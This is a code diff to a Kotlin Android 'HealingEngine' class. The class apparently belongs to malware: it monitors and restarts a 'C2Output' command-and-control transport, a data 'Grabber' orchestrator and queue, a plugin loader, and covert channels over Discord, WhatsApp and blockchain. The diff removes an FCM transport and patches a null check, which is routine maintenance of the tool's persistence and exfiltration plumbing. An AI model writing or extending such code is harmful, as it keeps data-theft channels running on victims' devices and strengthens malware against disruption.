@@ -43,7 +43,6 @@ class HealingEngine(private val context: Context) {
     private var discordRef: DiscordGatewayClient? = null
     private var whatsAppRef: WhatsAppClient? = null
     private var nativeTransportRef: NativeWhatsAppTransport? = null
-    private var fcmTransportRef: FcmTransport? = null
     private var blockchainTransportRef: BlockchainTransport? = null
     private var grabberOrchRef: GrabberOrchestrator? = null
     private var pluginLoaderRef: PluginLoader? = null
@@ -56,7 +55,6 @@ class HealingEngine(private val context: Context) {
     fun setDiscord(d: DiscordGatewayClient?) { discordRef = d }
     fun setWhatsApp(w: WhatsAppClient?) { whatsAppRef = w }
     fun setNativeTransport(n: NativeWhatsAppTransport?) { nativeTransportRef = n }
-    fun setFcm(f: FcmTransport?) { fcmTransportRef = f }
     fun setBlockchain(b: BlockchainTransport?) { blockchainTransportRef = b }
     fun setGrabberOrch(g: GrabberOrchestrator?) { grabberOrchRef = g }
     fun setPluginLoader(p: PluginLoader?) { pluginLoaderRef = p }
@@ -104,13 +102,7 @@ class HealingEngine(private val context: Context) {
         subsystems.add(SubsystemHealth("NativeWA", nativeAlive,
             if (nativeAlive) "Active" else "Standby"))
 
-        // 7. FCM transport
-        val fcmOk = fcmTransportRef?.isConfigured() == true
-        val fcmAlive = fcmTransportRef?.connected?.value == true
-        subsystems.add(SubsystemHealth("FCM", fcmOk,
-            if (fcmAlive) "Connected" else if (fcmOk) "Configured, not polling" else "Not configured"))
-
-        // 8. Blockchain transport
+        // 7. Blockchain transport
         val bcOk = blockchainTransportRef?.isConfigured() == true
         subsystems.add(SubsystemHealth("Blockchain", bcOk,
             if (bcOk) "Configured" else "Not configured"))
@@ -130,7 +122,7 @@ class HealingEngine(private val context: Context) {
         val outputOk = currentOutputRef != null
         if (!outputOk) criticalIssues.add("No active transport — all outputs dead")
         subsystems.add(SubsystemHealth("C2Output", outputOk,
-            if (outputOk) currentOutputRef!!.getDeviceSuffix() else "NONE"))
+            if (outputOk) currentOutputRef?.getDeviceSuffix() ?: "NONE" else "NONE"))
 
         // 12. Grabber queue
         val queueCount = GrabberQueue.getQueuedCount()
@@ -206,13 +198,6 @@ class HealingEngine(private val context: Context) {
                 target.contains("Grabber", ignoreCase = true) && serviceRef != null -> {
                     grabberOrchRef?.setOutput(currentOutputRef)
                     grabberOrchRef?.start()
-                    true
-                }
-                target.contains("FCM", ignoreCase = true) -> {
-                    val s = serviceRef
-                    if (s != null) {
-                        fcmTransportRef?.start(CoroutineScope(SupervisorJob() + Dispatchers.IO))
-                    }
                     true
                 }
                 target.contains("Plugin", ignoreCase = true) -> {
